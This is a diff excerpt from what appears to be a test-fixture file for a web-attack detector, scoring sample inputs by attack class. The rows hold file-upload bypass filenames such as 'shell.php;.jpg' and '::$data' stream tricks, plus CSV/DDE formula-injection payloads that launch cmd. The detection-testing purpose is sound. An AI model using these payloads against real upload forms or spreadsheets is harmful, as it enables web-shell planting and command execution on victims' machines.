+{"param":"file","value":"shell.php.","origin":"vector","expect":{"class":"upload","score":3,"families":["upload_trailing_sep"]},"scores":{"upload":[3,["upload.upload_trailing_sep"]]}},
+{"param":"file","value":"file.php%0d%0a.jpg","origin":"vector","expect":{"class":"upload","score":5,"families":["upload_ext","upload_sep_img"]},"scores":{"upload":[5,["upload.upload_ext","upload.upload_sep_img"]]}},
+{"param":"file","value":"shell.php;.jpg","origin":"vector","expect":{"class":"upload","score":8,"families":["upload_ext","upload_semicolon","upload_sep_img"]},"scores":{"upload":[8,["upload.upload_ext","upload.upload_sep_img","upload.upload_semicolon"]]}},
+{"param":"file","value":"shell.php::$data","origin":"vector","expect":{"class":"upload","score":3,"families":["upload_stream"]},"scores":{"upload":[3,["upload.upload_stream"]]}},
+{"param":"file","value":"SHELL.PHP::$DATA","origin":"vector","expect":{"class":"upload","score":3,"families":["upload_stream"]},"scores":{"upload":[3,["upload.upload_stream"]]}},
+{"param":"file","value":"x shell.php::$data","origin":"vector","expect":{"class":"upload","score":3,"families":["upload_stream"]},"scores":{"upload":[3,["upload.upload_stream"]]}},
+{"param":"file","value":"shell.php;","origin":"vector","expect":{"class":"upload","score":5,"families":["upload_ext","upload_semicolon"]},"scores":{"upload":[5,["upload.upload_ext","upload.upload_semicolon"]]}},
 {"param":"cell","value":"=cmd|\" /C calc\"!A0","origin":"vector","expect":{"class":"csvi","score":9,"families":["csv_dde_tail","csv_formula","dde_prog"]},"scores":{"csvi":[9,["csvi.csv_formula","csvi.csv_dde_tail","csvi.dde_prog"]]}},
 {"param":"cell","value":"DDE (\"cmd\";\"/C calc\";\"!A0\")A0","origin":"vector","expect":{"class":"csvi","score":6,"families":["csv_dde_tail","dde_call"]},"scores":{"sqli":[2,["sqli.quote_break"]],"csvi":[6,["csvi.csv_dde_tail","csvi.dde_call"]]}},
 {"param":"cell","value":"=DDE(\"cmd\";\";\";\"!A0\")","origin":"vector","expect":{"class":"csvi","score":9,"families":["csv_dde_tail","csv_formula","dde_call"]},"scores":{"sqli":[2,["sqli.quote_break"]],"csvi":[9,["csvi.csv_formula","csvi.csv_dde_tail","csvi.dde_call"]]}},
